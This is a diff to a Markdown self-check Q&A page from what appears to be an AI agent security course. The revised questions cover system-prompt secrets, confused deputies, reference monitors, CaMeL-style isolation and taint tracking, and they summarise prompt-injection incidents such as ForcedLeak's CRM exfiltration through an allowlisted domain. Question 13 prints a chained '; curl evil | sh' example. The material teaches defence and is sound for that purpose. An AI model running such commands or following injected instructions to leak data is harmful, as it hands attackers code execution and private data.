@@ -1,7 +1,7 @@
-<!-- asp:meta id=X03 level=201 status=draft last_reviewed=2026-11 template=concept -->
+<!-- asp:meta id=X03 level=201 status=reviewed last_reviewed=2026-11 template=concept -->
 # Self-check review Q&A
 
-> **ASP-X03** · 🟡 201 · Status: ✍️ Draft · Last reviewed: 2026-11
+> **ASP-X03** · 🟡 201 · Status: ✅ Reviewed · Last reviewed: 2026-11
 
 ## TL;DR
 
@@ -9,7 +9,7 @@
 
 ## 🧠 Everyday analogy
 
-Flashcards and scenario drills work like sparring rounds: reading about security principles feels smooth until a teammate in an architecture review asks *"Your coding agent just read a public GitHub issue — what stops it from stealing `.env`?"* Testing yourself forces instant recall of trust boundaries and concrete controls.
+Self-check Q&A cards and scenario drills work like sparring rounds: reading about security principles feels smooth until a teammate in an architecture review asks *"Your coding agent just read a public GitHub issue — what stops it from stealing `.env`?"* Testing yourself forces instant recall of trust boundaries, architectural trade-offs, and concrete controls.
 
 ## The picture
 
@@ -57,9 +57,9 @@ An attacker needs **every** child of an `AND` node (like the three legs of the l
 
 </details>
 
-<details><summary>5. Name Saltzer & Schroeder's principle that forbids hiding API keys or hard rules inside a system prompt.</summary>
+<details><summary>5. A team keeps an internal webhook secret inside a system prompt because the prompt config is encrypted at rest and never shown in UI logs. Why does this fail, and which classic principles refute it?</summary>
 
-**Open design** (security must not depend on keeping algorithms or prompts secret) — alongside **Economy of mechanism** ([F06](../01-security-fundamentals/F06-secure-design-principles.md)).
+It violates **Open design** (security cannot rely on prompt secrecy) and **Economy of mechanism** ([F06](../01-security-fundamentals/F06-secure-design-principles.md)). Once runtime inference starts, plaintext system tokens enter the same context stream (`T01`), so jailbreaks (`A01`) or indirect injections (`A02`) extract or misuse the secret (`F18`, `L01`). Move credentials outside the model into a broker proxy (`K19`).
 
 </details>
 
@@ -99,15 +99,15 @@ Forwarding a client's token blindly through an MCP server breaks audience valida
 
 </details>
 
-<details><summary>12. Define the Confused Deputy problem using Norm Hardy's 1988 example.</summary>
+<details><summary>12. An MCP gateway shares one service-account Jira token across 500 engineers' requests. Why is this a Confused Deputy, and how do you fix it in greenfield vs. brownfield systems?</summary>
 
-A compiler held ambient authority to write `/sys/bill` and trusted an unprivileged user's `-debug` filename argument, overwriting billing records on the caller's behalf. Replacing ambient rights with per-object capabilities fixes it ([F10](../01-security-fundamentals/F10-least-privilege-confused-deputy.md)).
+Just like Norm Hardy's 1988 compiler (`/sys/bill`), the gateway validates its own broad token rather than caller authority, letting low-trust requests reach restricted projects ([F10](../01-security-fundamentals/F10-least-privilege-confused-deputy.md), [T03](../03-why-ai-breaks-security/T03-confused-deputy-at-scale.md)). Fix greenfield backends via `RFC 8693` per-user token exchange + `RFC 8707` `aud`; bridge legacy backends via gateway-enforced caller RBAC + per-user encrypted token vaults ([D10](../07-defenses/patterns/D10-agent-identity.md), [S08](../08-system-design/S08-mcp-gateway.md)).
 
 </details>
 
-<details><summary>13. What are Anderson's three requirements (1972) for a Reference Monitor?</summary>
+<details><summary>13. Your coding agent checks `cmd.startswith("git ")` before running `sh -c cmd` and leaves `.vscode/settings.json` writable. Which Reference Monitor requirements break?</summary>
 
-It must be **(1) always invoked** (complete mediation), **(2) tamper-proof**, and **(3) small/simple enough to verify** ([F11](../01-security-fundamentals/F11-reference-monitors-toctou.md)).
+Both **(1) Complete mediation** (checking a string prefix lets chained subshells `; curl evil | sh` slip straight into `/bin/sh -c`, unlike argv execution `B10`) and **(2) Tamper-proofness** (allowing the constrained agent to modify auto-approve configs disables the monitor, `B05`) ([F11](../01-security-fundamentals/F11-reference-monitors-toctou.md)).
 
 </details>
 
@@ -175,9 +175,9 @@ Direct injection comes from the person chatting with the bot (`A01`); indirect i
 
 </details>
 
-<details><summary>24. How do Dual LLM / CaMeL-style designs restore control/data separation?</summary>
+<details><summary>24. How do Dual LLM / Map-Reduce / CaMeL-style architectures restore control/data separation, and when should you pick Map-Reduce over full `CaMeL`?</summary>
 
-A privileged planner never reads raw untrusted content directly; untrusted text is routed through a tool-less quarantined LLM into typed/capability-tagged variables whose data-flow and sinks are policed deterministically outside the model ([T01](../03-why-ai-breaks-security/T01-code-data-collapse.md)).
+A privileged planner never reads raw untrusted content directly; untrusted text runs inside a tool-less quarantined reader yielding typed data/variables policed deterministically outside the model ([D02](../07-defenses/patterns/D02-injection-resistant-patterns.md)). Pick simple **LLM Map-Reduce** (`50 lines of code`) over full **CaMeL** for document summarization or triage, and remember upfront `CaMeL` planning breaks on reactive browser clicks or IDE test-repair loops (`K07`).
 
 </details>
 
@@ -227,9 +227,9 @@ The malicious npm postinstall script weaponized local AI coding CLIs already ins
 
 </details>
 
-<details><summary>32. What was the $5 twist in Salesforce Agentforce's ForcedLeak?</summary>
+<details><summary>32. In Salesforce Agentforce's ForcedLeak, an allowlisted Content Security Policy (`CSP`) domain still allowed silent CRM exfiltration. What architectural hygiene lesson did that expose?</summary>
 
-Stored indirect injection from a Web-to-Lead form exfiltrated CRM data via an image URL pointing to an expired domain that remained on the Content Security Policy allowlist — which the researchers bought for $5 ([B11](../06-breach-anatomies/B11-forcedleak.md), [incident-atlas](../06-breach-anatomies/incident-atlas.md)).
+Stored indirect injection from Web-to-Lead data embedded exfiltration payloads pointing to an **abandoned domain left on the CSP allowlist** (bought by researchers for `$5`) ([B11](../06-breach-anatomies/B11-forcedleak.md), [K21](../07-defenses/techniques/K21-safe-rendering.md)). Teams must pair Markdown URL stripping with active CSP allowlist pruning and strict `img-src 'none'` defaults (`D08`).
 
 </details>
 
@@ -296,21 +296,21 @@ Security design reviews test whether you can reason from **principles → trust 
 
 ## ✅ Check yourself
 
-<details><summary>Question 1: Can you explain all three legs of the Lethal Trifecta and one concrete control breaking each leg without looking at your notes?</summary>
+<details><summary>Synthesis 1: Your team ships an inbox copilot using dynamic session taint (`D04`, `K13`), and users complain it locks up after reading one external newsletter. How do you preserve safety without permanent lockouts?</summary>
 
-Private data (drop via scoped tokens / ACLs), Untrusted input (isolate in quarantined Dual LLM), External comms (disable auto-rendered Markdown URLs, egress allowlists, or sink blocks when tainted).
-
-</details>
-
-<details><summary>Question 2: Which two real CVEs illustrate why a coding agent must never modify its own settings or MCP config?</summary>
-
-GitHub Copilot / VS Code `CVE-2025-53773` (`chat.tools.autoApprove`) and Cursor CurXecute `CVE-2025-54135` (creating `.cursor/mcp.json`).
+Scope taint **per email thread or isolated sub-task worker** rather than holding one permanent 8-hour boolean lock, downgrade tainted external sends into **staging drafts** displaying exact recipient diffs (`S01`), allow vetted internal corporate URLs (`K18`), and reserve irreversible sends for explicit content-bound user approval (`D06`).
 
 </details>
 
-<details><summary>Question 3: How do you test yourself practically on these questions?</summary>
+<details><summary>Synthesis 2: Your PM wants to launch an AI coding feature in 2 weeks while AppSec insists on Firecracker microVMs, SPIFFE mTLS, and full CaMeL. How do you sequence controls across Day-1, Day-30, and Day-90?</summary>
 
-Run through the Break-and-Fix labs (`L00`–`L21`) and walk a peer through the worked PR-bot review in `ASP-S00`.
+Follow phased hardening ([S00](../08-system-design/S00-design-review-method.md), [X01](agent-builder-checklist.md#p0-day-1-must-ship)): ship **`[P0]` Day-1 Must-Ship** controls first (read-only/draft scope, secret brokering out of `.env`, config file protection, basic egress/render guards, and kill switch); add containerized isolation, CI eval gates, and short-lived STS tokens by **Day-30**; and enforce ephemeral microVMs, SPIFFE mTLS, and full continuous red-teaming by **Day-90** — recording any deferred items via time-boxed **30–90 day risk waivers** ([X07](ai-launch-governance.md)).
+
+</details>
+
+<details><summary>Synthesis 3: An enterprise customer's legacy ERP refund API ignores OAuth scopes and still accepts raw dollar fields. How do you apply D10 and S05 without rewriting the ERP?</summary>
+
+Wrap the legacy ERP behind a deterministic **Policy/Ledger BFF Facade** ([S05](../08-system-design/S05-refund-agent.md)): keep the ERP static secret inside the BFF broker ([D10](../07-defenses/patterns/D10-agent-identity.md)), pass only `(order_id, reason_code)` from the LLM, verify order ownership and rolling CRM+bot caps server-side before computing the payout, and enforce `idempotency_key` deduplication.
 
 </details>
 
